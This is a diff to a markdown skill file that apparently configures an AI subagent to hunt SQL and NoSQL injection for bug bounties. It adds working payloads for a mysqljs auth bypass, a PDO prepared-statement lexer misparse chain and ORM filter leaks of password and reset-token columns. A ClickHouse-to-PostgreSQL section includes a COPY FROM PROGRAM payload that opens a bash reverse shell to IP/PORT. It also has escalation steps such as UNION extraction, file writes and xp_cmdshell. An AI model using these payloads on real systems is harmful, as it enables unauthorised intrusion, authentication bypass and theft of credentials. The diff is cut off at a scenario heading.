@@ -1,5 +1,5 @@
 ---
-description: Hunting skill for sqli vulnerabilities. Classic SQLi, blind/time-based, second-order, ORM raw-fragment SQLi, MongoDB $regex/$where injection including modern NoSQL injection (Rocket.Chat CVE-2021-22911 MongoDB $regex, Mongoose ORM CVE-2024-53900 $where bypass), modern ORM raw-fragment SQLi (Django CVE-2024-42005, Sequelize GHSA-wrh9-cjv3-2hpw), second-order SOQL injection (HackerOne Salesforce), time-based blind SQLi in GraphQL resolvers, and SQLi on OIDC-proxy backends. Use when hunting SQLi / NoSQLi on any target.
+description: Hunting skill for sqli vulnerabilities. Classic SQLi, blind/time-based, second-order, ORM raw-fragment SQLi, MongoDB $regex/$where injection including modern NoSQL injection (Rocket.Chat CVE-2021-22911 MongoDB $regex, Mongoose ORM CVE-2024-53900 $where bypass), mysqljs/mysql type-dependent escape() bypass (Object param coerced by Express urlencoded → backtick-quoted identifier → auth bypass), modern ORM raw-fragment SQLi (Django CVE-2024-42005, Sequelize GHSA-wrh9-cjv3-2hpw), ORM Leak (user-controlled filter field/operator exfiltrating sensitive columns — Harbor CVE-2025-30086, Directus CVE-2025-64748, OData/Entity Framework $filter/$expand, Prisma reset-token object injection), second-order SOQL injection (HackerOne Salesforce), time-based blind SQLi in GraphQL resolvers, PDO emulated-prepare lexer misparse (NUL-byte/backslash-broken identifier and string lexing turning "escaped and bound" queries injectable — Searchlight/DUCTF 'legendary'), and SQLi on OIDC-proxy backends. Use when hunting SQLi / NoSQLi on any target.
 mode: subagent
 permission:
   read: allow
@@ -144,6 +144,7 @@ SQL injection remains one of the highest-paying vulnerability classes in bug bou
 - **Third-party plugins on enterprise installs** — WordPress plugins, CMS extensions running on corporate domains (Uber's Huge IT Video Gallery)
 - **Internal tooling exposed externally** — Apache Airflow, GitHub Enterprise, admin dashboards
 - **NoSQL backends (MongoDB)** — often overlooked, same injection class, different syntax
+- **PHP/PDO apps mixing manual fragments with bindings** — PDO emulates prepared statements by default (MySQL) and lexes the query itself; one lexer misparse (NUL in backticks, backslash-before-quote) turns "correctly escaped" input into an injectable placeholder — the "impossible SQLi" class (DUCTF `legendary`, one team solved)
 
 **Asset types that pay most:**
 - Production APIs with `/search`, `/filter`, `/sort`, `/report` parameters
@@ -187,7 +188,9 @@ axios.get('/report?from=' + startDate + '&to=' + endDate)
 - Apache Airflow endpoints (`/admin/`, `/api/experimental/`)
 - GitHub Enterprise (`/_graphql`, `/search`, `/api/v3/`)
 - Node.js + MongoDB combinations (check for `$where`, `$regex` in request bodies)
+- Node.js + Express + mysqljs/mysql (check for `password[password]=`, JSON body Object coercion on login fields — `escape()` type-dependent, Object → backtick identifier SQLi)
 - PHP applications returning verbose MySQL errors
+- PHP + PDO where identifiers are interpolated (`$col`, table names, ORDER BY keys) — emulation (default ON for MySQL) means PDO's own re2c lexer parses the statement; a `HY093 Invalid parameter number` response to a `?%00` probe means you smuggled a bind placeholder (see Payload section)
 
 **Content-type signals for NoSQL:**
 - `Content-Type: application/json` bodies with nested object parameters
@@ -220,6 +223,9 @@ axios.get('/report?from=' + startDate + '&to=' + endDate)
 - **Numeric path-segment boolean row-presence oracle** — on JSON APIs, `.../number_trips/1/999%20or%201=1--` returns a random JSON row while `or 1=2--` returns empty — the boolean is keyed on *row presence* in the response JSON, not page text or timing (inDrive, Postgres) (#2051931).
 - **Path-segment UNION rendered on-page** — `GET /commenthistory/123 %20union%20select 1,2,@@VERSION#` — a UNION through a URL **path id** whose output renders into the page body; version comments and `#` work in path context (#1046084).
 - **Nested JSON-body filter keys** — `POST {"filters":{"name":"..."}}` — JSON-body object keys (`filters.name`) need sqlmap `-p 'filters.name'` targeting (the fully-qualified JSON path), same class as PHP `data[account][id]` array names (Oracle, #3257171).
+- **Express Object-coercion on login/auth params** — `username[username]=x&password[password]=1` or JSON body `{"password":{"password":1}}` delivers an *Object* into a mysqljs `escape()`-wrapped query; the Object escapes to backtick-quoted identifier `password` = 1 → `password = password` or `(1=1)=1` → auth bypass. Affects `connection.escape()`, `mysql.escape()`, `pool.escape()`. Root: mysqljs/sqlstring type-dependent escaping; fix is `stringifyObjects: true` + type checks (stypr/Flatt). This is the *classic SQLi* analogue of NoSQL operator injection — same Express param-name trick, different backend.
+- **Robust filter/search APIs (ORM Leak surface)** — any endpoint where the user names the *field* and/or *operator* of a filter: Harbor-style `?q=email=~x` DSLs, `?$filter=...&$expand=...` on OData (hit `/$metadata` first — the EDM auto-includes associated types, so `User.Password` is queryable via `$expand`), `filter[field][op]=`, GraphQL `where` inputs, Ransack `?user[password_contains]=`. Once field/operator control is confirmed, aim it at `password`/`salt`/`token`/`tfa_secret`/`resetToken`/`ApiToken` — no UNION needed, the row-set diff is the oracle (Directus CVE-2025-64748, Harbor CVE-2025-30086).
+- **PDO emulated-prepare misparse** — any request that reaches `PDO::prepare()` with a mix of manual fragments/interpolated identifiers and bound params. The emulation lexer decides where `?`/`:name` placeholders live; feeding `?%00` (NUL inside a backtick identifier), `?%23%00`, or `\%27?--` (backslash vs quote on Postgres) can flip your input into a placeholder — `HY093 Invalid parameter number` is the tell that a "safe" query just became injectable. Fuzz NUL-containing probes even when plain `%00` is silent; PHP ≤8.3 needs no NUL at all inside backticks.
 
 ---
 
@@ -237,6 +243,7 @@ axios.get('/report?from=' + startDate + '&to=' + endDate)
    - Database error messages (immediate confirmation)
    - Response length change
    - HTTP 500 errors
+   - PHP/PDO: also send `?%00` (and `?%23%00`) — `SQLSTATE[HY093] Invalid parameter number` means the emulated-prepare lexer just turned your byte into a bind placeholder; chain it like an extra bound param (see Payload section)
 
    **Burp wiring:** Fire each probe via `burp_send_http1_request(content, targetHostname, targetPort, usesHttps)` and inspect the response body in the return value. Save confirmed error-based SQLi with `burp_create_repeater_tab(content, targetHostname, targetPort, usesHttps, tabName="sqli-error-based")`.
 
@@ -256,15 +263,24 @@ axios.get('/report?from=' + startDate + '&to=' + endDate)
    - Replace string value with `{"$gt": ""}` in JSON
    - Try `param[$ne]=invalid` in query strings
 
-8. **Automate confirmation** — Run an automated SQLi tool on confirmed candidates to enumerate databases without manual effort.
+8. **Test ORM Leak (filter-on-sensitive-field)** — On every list/search/filter API, verify whether the *field* and *operator* are attacker-controlled, then aim them at sensitive columns:
+   - Field swap: `?q=password=~$2y$`, `filter[password][contains]=a`, `?$filter=password gt 'a'` — row-set present vs empty is the boolean oracle (no UNION required).
+   - Relational pivot (Django/Beego): `created_by__user__password__contains=x`.
+   - Expression bypass: `email__password__startswith` — in Beego this *equals* `password__startswith` (later `__` segments overwrite non-relational fields), defeating first-section-only deny-lists.
+   - Operator injection (Prisma): deliver the filter value as an object — `{"resetToken": {"not": "E"}}` in a JSON body, `resetToken[not]=E` with the `extended` urlencoded parser, or `Cookie: resetToken=j:{'not':'E'}` (cookie-parser JSON cookies) → password-reset/auth bypass.
+   - OData: `GET /$metadata` → find sensitive fields → `$expand` them off an in-scope list endpoint; `AllowedFunctions.None` is bypassed with `gt`/`lt` logical operators.
 
-9. **Escalate impact** — Attempt:
+   **Burp wiring:** save a confirmed filter-oracle with `burp_create_repeater_tab(content, targetHostname, targetPort, usesHttps, tabName="orm-leak-<field>")` — keep the empty-vs-nonempty row-set pair as evidence.
+
+9. **Automate confirmation** — Run an automated SQLi tool on confirmed candidates to enumerate databases without manual effort.
+
+10. **Escalate impact** — Attempt:
    - `UNION`-based extraction (enumerate columns first)
    - `INFORMATION_SCHEMA` dump
    - File read/write (`LOAD_FILE`, `INTO OUTFILE`) if permissions allow
    - Stacked queries for RCE (MSSQL `xp_cmdshell`)
 
-10. **Document the full chain** — Capture Burp repeater request/response, automated scanner output, and proof of data extraction (non-sensitive fields only for report).
+11. **Document the full chain** — Capture Burp repeater request/response, automated scanner output, and proof of data extraction (non-sensitive fields only for report).
 
    **Burp wiring:** Save the full exploit chain with `burp_create_repeater_tab(content, targetHostname, targetPort, usesHttps, tabName="sqli-<type>")` — include the initial probe, the confirmed injection, and any data-extraction queries as separate Repeater tabs.
 
@@ -535,6 +551,185 @@ model.getAll(["ckey","cvalue from test where 1=0 union all select 0,'sqli','sqli
 {"$where": "this.roles.includes('admin') && /^A/.test(this.services.password.reset.token)"}
 ```
 
+
+*mysqljs/mysql type-dependent escape() bypass (stypr, Flatt)* — Express parses `password[password]=1` as an Object, not a String; `escape()` turns Objects into `` `key`='val' `` (backtick-quoted identifier), creating a column-to-column or always-true comparison:
+```sql
+-- login form Object coercion (GET/POST urlencoded, extended parser)
+username=admin&password[password]=1
+-- same via JSON body (if endpoint accepts JSON)
+{"username":"admin","password":{"password":1}}
+-- resulting SQL after escape() on Object {"password":1}
+--   ... WHERE username = 'admin' AND password = `password` = 1
+--   (backtick-quoted identifier `password` treated as column; 1 is numeric)
+-- other type-confusions: Boolean → TRUE/FALSE, Array → comma-list, array-of-Array → nested parens
+-- detection: send password[password]=1 vs password=1 — differential response (auth success vs fail)
+-- also works on connection.escape(), mysql.escape(), pool.escape()
+-- remediation: mysql.createConnection({stringifyObjects: true}) + typeof checks before query
+```
+
+## PDO Emulated-Prepare Parser Misparse (Searchlight / DUCTF 'legendary')
+
+**Class:** PDO emulates prepared statements by default (MySQL) and lexes the whole statement with its own re2c scanner to find `?`/`:name` placeholders (it must skip strings, identifiers, comments — see the CTF `TODO: refactor this ?` comment case). Trick the lexer into treating attacker bytes as a bind placeholder in a context the developer "escaped safely" → `HY093` → PDO substitutes a bound value into attacker-shaped SQL. `?` inside an interpolated identifier, or a manual `LIKE` fragment, is enough.
+
+```sql
+-- detector: SQLSTATE[HY093] Invalid parameter number: number of bound variables does not match
+-- MySQL (emulation ON = default; identifier interpolated with `...` + backtick-doubling):
+col=?%00                     -- NUL inside backticks: identifier rule is ANYNOEOF [\001-\377], backtracks;
+                             --   ` falls to SPECIALS (SKIP_ONE), ? becomes BIND_POS placeholder
+col=?%23%00                  -- `?#\0` — # comment stops the lexer right after your placeholder
+&name=x`%23&col=?%23%00      -- bound `name` value substituted INTO the identifier context → SELECT `'x'#...
+&name=x`;%23&col=?%23%00     -- semicolon ends the statement (NUL cannot sit inside a MySQL comment)
+-- full chain: escape the identifier with a backslash-before-? so the derived alias matches
+--   PDO escapes ' → \' in the substituted value, so name carries a leading backslash:
+?name=x` FROM (SELECT table_name AS `'x` from information_schema.tables)y;%23&col=\?%23%00
+-- manual-fragment + prepare mix (custom escaping around LIKE '%$sku%'):
+sku=?%00                     -- same HY093 → same chain; plain %00 alone is silent (fuzz ?%00 anyway)
+-- Postgres (only when PDO::ATTR_EMULATE_PREPARES => true — common "performance" setting):
+sku=\%27?--                  -- \’ fakes the lexer's backslash-escape assumption; quote() output is
+                             --   plain '...', so ? sits OUTSIDE the string in the lexer's view
+--   follow-up: UNION SELECT 1337,chr(33),1337,chr(33)--
+-- PHP <=8.3 (single shared scanner for all dialects): backtick NOT in SPECIALS at all →
+--   smuggle ? or : into any `ident` with NO null byte; every string assumed backslash-escaped
+--   even on Postgres → $pdo->quote() output misparsed
+-- engine matrix: MySQL vulnerable by default | Postgres iff emulation enabled | SQLite never (NUL = tokenization error)
+-- defenses/negatives: $pdo->quote() escapes NUL (blocks the %00 variant); ATTR_EMULATE_PREPARES=false;
+--   PHP 8.4+ per-dialect scanners; block NUL at input; never mix constructed fragments with bindings
+```
+
+## ORM Leak — Filter on Sensitive Fields (elttam)
+
+**Class:** the attacker controls the **field** and/or the **operator** of an ORM filter/search expression, so the database applies predicates over columns that must never be queryable — `password`, `salt`, `token`, `tfa_secret`, `resetToken`, `ApiToken`, `is_admin`. No UNION, no stacked query: the filter itself is the oracle (row-set present/absent, length diff, error, timing). elttam's engagement data says basic ORM Leaks show up **more often than SQLi**. Class introduced in the elttam *plORMbing* series (Django → Prisma → Beego) with a Black Hat EU briefing. Semgrep rules: `github.com/elttam/semgrep-rules` (Django, Prisma, Beego, Entity Framework).
+
+**Root cause does not need a "leaky" ORM** — any app that parses user input into filter expressions without a deny-list on sensitive attributes is affected. Django/Beego/Prisma need one line; Entity Framework/OData/Sequelize need a custom search parser. Best detection method: dynamic (find search/filter functionality) → static (trace the query logic).
+
+### Surfaces
+- **Free-form query DSLs** — Harbor `GET /api/v2.0/users?q=email=~elttam.com` (Beego `q` → `email__icontains`); probe `?q=password=~$2y$` on any user-list endpoint
+- **OData** — `GET /$metadata` first: the EDM auto-includes associated types even when only `Article` was registered, so `?$expand=CreatedBy` leaks `User.Password`/`ApiToken`; then `?$filter=password gt 'a'` behind `[EnableQuery]`. Even hardened `[EnableQuery(AllowedQueryOptions = AllowedQueryOptions.Filter, AllowedFunctions = AllowedFunctions.None)]` still permits logical `gt`/`lt` comparisons on sensitive fields — disabling functions is not disabling fields; the EDM deny-list fix is `[IgnoreDataMember]` on sensitive properties (and deny-lists rot — one forgotten field leaks)
+- **Search-all-fields utilities** — Directus CVE-2025-64748 (`LOWER(token) LIKE ?` and `tfa_secret` in `directus_users` search), Rails Ransack (all model attributes filterable by default — Lukas Euler, *Ransacking your password reset tokens*), EF `TextFilter` (`GetProperties().Where(string)` → `Password LIKE %term%`), Label Studio `apply_filter`
+- **Filter/array params** — `filter[password][contains]=a`, `filters={"password":{"$gt":""}}`, GraphQL `where` inputs, `?search=`, `?q=`, `?query=`
+- **Middleware that maps strings → operators** — app code translating `gte`/`contains` strings into Sequelize/Prisma/TypeORM operator objects re-introduces the class even in "safe" ORMs (Sequelize symbols are safe until a middleware string-maps them)
+
+### Payloads
+
+Field control (row-set = boolean oracle; aim at a secret prefix):
+```
+?q=email=~a                      # Beego/Django-style: rows where email contains 'a'
+?q=password=~$2y$11$              # hash-prefix probe → matching-row count
+?$filter=password gt 'a'          # OData logical operator (works when contains/startswith are disabled)
+?$filter=password ge 'm' and password lt 'n'   # binary-search the hash/secret char-by-char
+?$expand=CreatedBy                # leak sensitive fields on the *associated* object
+filter[password][contains]=a      # array/filter param dialect
+```
+
+Relational pivot (Django/Beego double-underscore) — reach sensitive fields on connected objects:
+```
+?search=x   →  created_by__user__password__contains=x
+              user__memberships__org__api_token__startswith=abc
+```
+
+Beego `parseExprs` bypass — a non-relational field used in a relational position is *overwritten* by the next segment, so a deny-list that validates only the first section is bypassed:
+```
+email__password__startswith   ≡   password__startswith
+# Harbor patch 1 (filter:'false' annotations on Password/Salt) died exactly here
+```
+
+App-side operator insertion — Harbor limits the expression to ONE `__`, but the app appends the operator itself from the value format:
+```
+q=email__password=~abc   →  qs.Filter(key+'__icontains', value)   # single-__ check passes, operator added server-side
+```
+
+Prisma object-injection (type confusion → operator injection → auth bypass; conceptually NoSQL injection):
+```json
+POST /user/reset-password
+{"resetToken": {"not": "E"}, "password": "attacker-pass"}
+```
+`contains` avoids touching the first user in the table. Delivery vectors (input is never type-checked):
+- JSON body: `{"resetToken": {"not": "E"}}`
+- URL-encoded, `extended` parser: `resetToken[not]=E` (Express 4 query-string default; `extended:true` body opt-in in Express 5)
+- cookie-parser JSON cookies: `Cookie: resetToken=j:{'not': 'E'}` (any `j:`-prefixed cookie value is `JSON.parse`d)
+
+### Oracles (ranked)
+1. **Row-set diff** — filter on the secret: matching rows returned vs empty list.
+2. **Error-based** — ReDoS payloads against MySQL produce error pages (response length is not the only oracle).
+3. **Time-based** — Prisma relational/time-based → `plormber` tool.
+4. **Char-by-char logical operators** — `gt`/`lt` binary search when `startswith`/`contains` functions are disabled (`AllowedFunctions.None`-style protections).
+
+### Patch-bypass rules (Harbor CVE-2025-30086, 3 patches)
+1. Deny-list field annotations (`filter:'false'`) — validated the **first** `__` section only → bypassed by Beego `parseExprs` overwrite.
+2. Single-`__` limit — bypassed because the **app** inserts the operator from the value format.
+3. Final fix (v2.14.0): allow-list the **operator** in the second section and validate the entire expression.
+
+Lesson: any partial validation (field only, expression head only, operator separate) is bypassable. Strapi CVE-2023-34235 is the same shape — inserting a WHERE condition with a field that doesn't exist on the model, past the CVE-2023-22894 patch. The underlying Beego `parseExprs` overwrite was reported upstream without an adequate response and remains in the latest Beego release (v2.3.8).
+
+### Collation gotcha (breaks logical-operator extraction)
+- Default **case-insensitive** collation: MariaDB, MySQL, SQLite, MSSQL — `gt`/`lt`/`LIKE` probes silently fold case.
+- App-layer vs DB-layer case handling: Django/Beego try to enforce case at the app layer; Prisma/Entity Framework defer entirely to the DB. Django + SQLite: `__startswith` is case-insensitive (SQLite `LIKE`), `__regex` preserves case.
+- Byte order ≠ collation sort order (MSSQL `SQL_Latin1_General_CP1_CI_AS` sorts symbols below alphanumerics and mixes case) — obtain the real sort order for the DB's collation before binary-searching, or the search is wrong.
+
+### Collation sort-order discovery (run before `gt`/`lt` binary search)
+
+Derive the DB's real character ordering first — guessing byte order silently corrupts every comparison:
+```sql
+-- MSSQL: default collation + STRING_AGG sort over master.dbo.spt_values (type 'P' number range)
+SELECT CONVERT(varchar(256), SERVERPROPERTY('collation'));   -- e.g. SQL_Latin1_General_CP1_CI_AS
+DECLARE @input_string NVARCHAR(MAX) = ' !"#$%&''()*+,-./0123456789:;<=>?@ABCDEFGHIJKLMNOPQRSTUVWXYZ[\]^_`abcdefghijklmnopqrstuvwxyz{|}~';
+WITH SortedChars AS (
+  SELECT SUBSTRING(@input_string, number, 1) AS Char
+  FROM master.dbo.spt_values WHERE type = 'P' AND number <= LEN(@input_string)
+)
+SELECT STRING_AGG(Char, '') WITHIN GROUP (ORDER BY Char COLLATE SQL_Latin1_General_CP1_CI_AS) FROM SortedChars;
+-- → '-!'#$%&()*,./:;?@[\]^_`{|}~+<=>0123456789AabBCcdDEefFGghHIijJKklLMmnNOopPqQrRSstTUuvVWwxXYyzZ'
+--   (symbols sort BELOW alphanumerics; case mixed by CI collation — binary search MUST use this order)
+
+-- MySQL/MariaDB: default collation + sort_letters() stored procedure (cursor → temp table → GROUP_CONCAT)
+SELECT @@character_set_database, @@collation_database;   -- e.g. utf8mb4 / utf8mb4_0900_ai_ci
+SHOW COLLATION WHERE `Default` = 'Yes';
+CALL sort_letters();   -- GROUP_CONCAT(letter ORDER BY letter SEPARATOR '') over the printable-ASCII set
+-- → '_-,;:!?.''()[]{}@*/&#%`^+<=>|~$0123456789AaBbCcDdEeFfGgHhIiJjKkLlMmNnoOpPqQrRsStTuUvVwWxXyYzZ'
+
+-- PostgreSQL: per-database collation + string_agg over generate_series
+SELECT datname, datcollate FROM pg_database;   -- e.g. en_US.utf8
+WITH t(s) AS (VALUES ('<printable-ascii-string>'))
+SELECT string_agg(substr(t.s, g.g, 1), '' ORDER BY substr(t.s, g.g, 1))
+FROM t CROSS JOIN LATERAL generate_series(1, length(t.s)) g;
+
+-- SQLite: recursive-CTE char sort (UNION ALL walk + ORDER BY, group_concat back together)
+-- WITH cte1(r,current,rest) AS (SELECT rowid, substr(s,1,1), substr(s,2) FROM demo
+--   UNION ALL SELECT r, substr(rest,1,1), substr(rest,2) FROM cte1 WHERE length(rest) > 0 LIMIT 255),
+-- cte2 AS (SELECT * FROM cte1 ORDER BY r,current)
+-- SELECT r, group_concat(current,'') FROM cte2 GROUP BY r;
+```
+
+---
+
+## Cross-Engine Table-Function SQLi — Wrong Escaping Dialect (ClickHouse → PostgreSQL)
+
+Analytical deception: a *safe-looking* SQL layer that escapes quotes for **the wrong dialect**, then forwards the query to a second engine whose quoting rules differ. ClickHouse's `postgresql()` table function (and siblings `mysql()`, `sqlite()`, `s3()`, `url()`) accepts attacker-influenced table/schema arguments and builds an internal PostgreSQL query server-side.
+
+**The escaping bug (ZDI-25-099).** ClickHouse escapes `'` MySQL-style as `\'`. PostgreSQL with `standard_conforming_strings=on` (default since 9.1) treats backslash as a *literal character*, so `'posthog_table\''` closes the string at the backslash-quote boundary and leaves a dangling quote — classic breakout:
+
+```
+-- input table name:  posthog_table'
+-- ClickHouse emits:  ... WHERE relname = 'posthog_table\''
+-- PostgreSQL sees:   string 'posthog_table\' + dangling ' → injection
+```
+
+**Read-only transaction breakout.** ClickHouse HTTP GET requests run inside a read-only transaction. `;END;` terminates it cleanly; everything after is attacker SQL in a fresh transaction.
+
+**Escaping-the-escaper — dollar-quoting.** Any single quotes in the attacker SQL would be re-escaped by ClickHouse's broken escaper and corrupt the payload. PostgreSQL dollar-quoting (`$$...$$`) encloses literals without any single quotes, so the payload survives *both* parsers; a `#` comments out the trailing table-function arguments. Terminal primitive is `COPY ... FROM PROGRAM` → OS command as the postgres OS user (see `hunt-rce` Chain 2):
+
+```sql
+SELECT * FROM postgresql('db:5432','posthog', "posthog_use')) TO STDOUT; END; DROP TABLE IF EXISTS cmd_exec; CREATE TABLE cmd_exec(cmd_output text); COPY cmd_exec FROM PROGRAM $$bash -c \"bash -i >& /dev/tcp/IP/PORT 0>&1\"$$; SELECT * FROM cmd_exec; --", 'posthog', 'posthog') #
+```
+
+(The third argument is double-quoted — another dialect seam — so ClickHouse passes it through without its single-quote escaper applied.)
+
+**Detection / hunt signals:**
+- Any "table function", "federated query", or "external database" feature that takes hostname + table/schema as config: ClickHouse `postgresql()`/`mysql()`, Trino/Presto catalogs, DuckDB `postgres_scan`, MySQL FEDERATED engine, BigQuery external tables.
+- Source smell: an escape helper doing `s.replace("'", "\\'")` (or `addslashes`) immediately before building a query sent to a **non-MySQL** backend.
+- Weak/default internal DB credentials (docker-compose defaults like `db:5432` + `posthog/posthog`) amplify SQLi → RCE.
+- The query engine's HTTP port is itself an SSRF sink (ClickHouse 8123 answers GET with query results, no auth by default) — any SSRF that reaches it becomes this SQLi class. SSRF half in `hunt-ssrf` (test-only-validation subsection).
+
 ---
 
 ## Common Root Causes
@@ -578,6 +773,16 @@ model.getAll(["ckey","cvalue from test where 1=0 union all select 0,'sqli','sqli
 19. **Escaping/masking that hides real exposure** — `wp_magic_quotes()` globally escapes GET/POST/COOKIE, so an otherwise-injectable WP plugin "fails" in production. If a WP SQLi theoretically works but doesn't fire, check whether a theme/plugin resets magic quotes; and hunt `explode(',', $param)` + loop-`UNION` constructions (multi_layer_map_list). A negative probe here is a masking artifact, not a false negative.
 
 20. **Error-to-source reconstruction** — pairing two distinct error outputs from the same param (`crs_id=%0a` → "Error converting data type varchar to numeric" vs `crs_id=0` → "BOF or EOF") can reconstruct the surrounding source lines incl. the inline `SELECT ... WHERE X =` and the input-fetch call. Also use the 4-way triage differential: 200 render / TCP-reset (WAF blocked `ORDER BY`) / unhandled exception / "Invalid name parameter" echo — it distinguishes WAF-vs-app filtering in one shot.
+
+21. **User controls the filter field and/or operator** — robust search APIs that parse `field=value`, `field~value`, `field[gte]=`, `$filter=expr` into ORM lookups with no deny-list on sensitive attributes. The ORM parameterizes the *value* safely while the attacker picks the *column* — no SQLi exists, yet passwords/tokens are searchable (Harbor CVE-2025-30086 `q=` DSL, Ransack default-allow, OData `[EnableQuery]`).
+
+22. **Search-all-fields utility functions** — a helper that reflects over the model's string properties and ORs `LIKE %term%` across all of them (Entity Framework `TextFilter` via `GetProperties()`, Directus `token`/`tfa_secret` in `directus_users` search CVE-2025-64748, Label Studio `apply_filter`) silently makes every secret column a search key.
+
+23. **Filter values never type-checked** — Prisma `where: {resetToken: userInput}` assumes a string, but JSON bodies, Express `extended` urlencoded parsing, and cookie-parser `j:` JSON cookies deliver an *object*, injecting `not`/`contains`/`startsWith` operators → password-reset token validation bypassed (auth bypass without knowing any token).
+
+24. **mysqljs/mysql type-dependent escape() on non-string values** — `escape()` (from mysqljs/sqlstring) treats Objects differently: each enumerable property becomes `` `key`='val' `` (backtick-quoted identifier). Express urlencoded/JSON parsing coerces `password[password]=1` or `{"password":{"password":1}}` into an Object, so the query becomes `password = password` (always true) or `(1=1)=1` → auth bypass. Boolean/Array types also escape unexpectedly. Affects `connection.escape()`, `mysql.escape()`, `pool.escape()`. Root: escaping applied per-type without enforcing a String input; tutorial code (codeshack, tutsmake, nicesnippets) ships the vulnerable pattern. Fix: `stringifyObjects: true` + type checks (stypr/Flatt).
+
+25. **PDO emulated prepares + mixed manual fragments** — unless `PDO::ATTR_EMULATE_PREPARES=false`, PDO escapes and substitutes parameters itself, which requires its own incomplete SQL lexer (re2c) to locate `?`/`:name` placeholders. Any lexer disagreement with the real DB parser — NUL byte backtracking the backtick-identifier rule (MySQL), the lexer assuming backslash-escaped strings that Postgres never has (`pdo->quote()` output parsed as `\'`), PHP ≤8.3's single scanner lacking backtick handling entirely — lets attacker input become a placeholder where the developer interpolated an "escaped" identifier or fragment. Detection tell: `HY093 Invalid parameter number` from a param you meant as data. Fix: disable emulation, require PHP 8.4+, reject NUL, and never concatenate fragments into a `prepare()`d statement.
 
 ---
 
@@ -660,6 +865,19 @@ alice' && 1 ; && IFNULL(1,0) || 1<=>0--
 - The classic `alice' OR 1=1--` gets 403-blocked; the mutations above return all rows. Test with a WAF AND a real DB in the loop.
 - `/**/` comment replaces every space on charset-limited inputs (space-rejecting filters): `usr='/**/or/**/lastName!='` still parses.
 
+*Type-dependent escape() bypass (mysqljs/mysql Object coercion):*
+- Express urlencoded/JSON parsing turns `param[param]=` or `{"param":{"param":v}}` into an Object; mysqljs `escape()` emits `` `key`='val' `` (quoted identifier) instead of a quoted string → column-to-column comparison or always-true `x=x`.
+- Payloads: `password[password]=1` (urlencoded), `{"password":{"password":1}}` (JSON), Boolean/Array variants for unexpected escape output.
+- Detection: differential response between the string and Object forms of the same field; success on Object + failure on string confirms type-dependent escaping.
+- Bypass of `stringifyObjects: true`? Not found — but Array/Boolean still escape differently; always add explicit `typeof === 'string'` checks.
+
+*PDO parser-discrepancy bypass (emulated prepares — Searchlight):*
+- Emulation is the MySQL default, so PDO's lexer — not the DB — decides what a placeholder is. Send `?%00` / `?%23%00` inside any interpolated identifier or manual fragment; `HY093 Invalid parameter number` confirms a smuggled placeholder. Feed the *second* parameter a value carrying backtick / `;#` to reshape the query (bound values land in the identifier context).
+- NUL inside backticks backtracks the identifier rule (`ANYNOEOF` excludes `\0`), so the opening `` ` `` is skipped as `SPECIALS` and your `?` is lexed as a bind — while plain `%00` shows nothing.
+- Postgres + emulation on: `\%27?--` exploits the lexer's backslash-escape assumption against `pdo->quote()` output — a "correctly quoted, correctly bound" query becomes injectable.
+- PHP ≤8.3: the shared scanner has no backtick rule, so `?`/`:name` inside `` `ident` `` needs no NUL at all; strings are assumed backslash-escaped regardless of dialect.
+- Detection tell: `HY093` when you supplied exactly one bound param; fuzz `?%00` even where fuzzers stop at `'`/`"`/NUL alone. `$pdo->quote()` blocks the NUL variant only.
+
 *Cross-dialect keyword smuggling:*
 - MySQL versioned comments `/*!50000union*/` work even against MSSQL when the filter only expects MySQL conventions (`/GVDA1'+/%2f*!50000union*%2f+SELECT+@@version--+-`).
 - MSSQL `|` (bitwise OR) + `@@GLOBALVAR` fingerprint bypasses `OR 1=1` rules: `Customwho=31002/**/|/**/@@LANGID`.
@@ -689,6 +907,8 @@ Must be able to demonstrate at least one of:
 - Extract a row from `information_schema.tables`
 - Bypass authentication via boolean injection
 - For NoSQL: bypass login or extract collection data
+- For ORM Leak: demonstrate a secret-derived row-set/length/timing delta via a filter on a sensitive column (`gt`/`lt`/`contains` oracle, char-by-char extraction)
+- For mysqljs Object-escape: demonstrate auth bypass or a boolean-true condition via Object-coerced param (`password[password]=1` returning success vs string failing)
 
 If the only evidence is an error message change with no data extraction or timing proof, it may be informational only (like Report 1 — rated Low).
 
@@ -729,201 +949,237 @@ An internal `EXPLAIN (ANALYZE)` SQL tool wrapped its query in a `requires_new` t
 **Scenario E — SQLi Behind a Signature WAF (AWS ManagedRules bypass)**
 A Flask/MySQL API behind `AWSManagedRulesSQLiRuleSet` blocked the textbook `alice' OR 1=1--` but returned all rows for `alice' || '1' ; && 1<=>0 && 1-1 && 1<=>1 && 1#`. The rule-set's parser normalizes SQL differently than MySQL 8 evaluates it, so grammar-level mutations — statement termination, arithmetic truth values, `<=>` comparison — silently bypass. Lesson: WAF bypass is a first-class skill, not an afterthought; when a signature WAF 403s your classic payload, switch dialect, not just encoding.
 
+**Scenario G — mysqljs/mysql Object Coercion Auth Bypass (stypr/Flatt)**
+A Node.js/Express login endpoint used the tutorial-recommended `connection.escape()` around username/password before building the query, appearing secure. Express's urlencoded parser interpreted `password[password]=1` as an Object `{password: 1}` rather than a String. mysqljs `escape()` turned the Object into `` `password` = 1 `` (backtick-quoted identifier), so the SQL became `WHERE username = 'admin' AND password = password` — always true, full admin login without knowing any password. Same via JSON body `{"password":{"password":1}}`. Affects every app following the top Google tutorial (codeshack/tutsmake/nicesnippets). Fix: `stringifyObjects: true` + type checks. Lesson: "we escape all input" is a false sense of security when the escape function itself is type-dependent and the framework coerces param types; always enforce `typeof === 'string'` before the query.
+
 **Scenario F — Mobile ContentProvider Projection Injection (Nextcloud Android)**
 An exported `content://org.nextcloud/file` provider only applied its projection whitelist on the `ROOT_DIRECTORY` URI branch; other branches passed caller-supplied projection strings raw into SQLite. `--projection "* from ocshares --"` dumped the file-sharing table including `token` and `owner_share`, enabling forging authenticated share URLs and full `filelist.db` disclosure. Lesson: mobile attack surface is in scope — projection/selection injection is the mobile analogue of a GET parameter, and per-branch whitelist enforcement is only as good as the un-whitelisted branches.
+
+**Scenario H — "Impossible" SQLi via PDO Lexer Misparse (DUCTF `legendary` / Searchlight)**
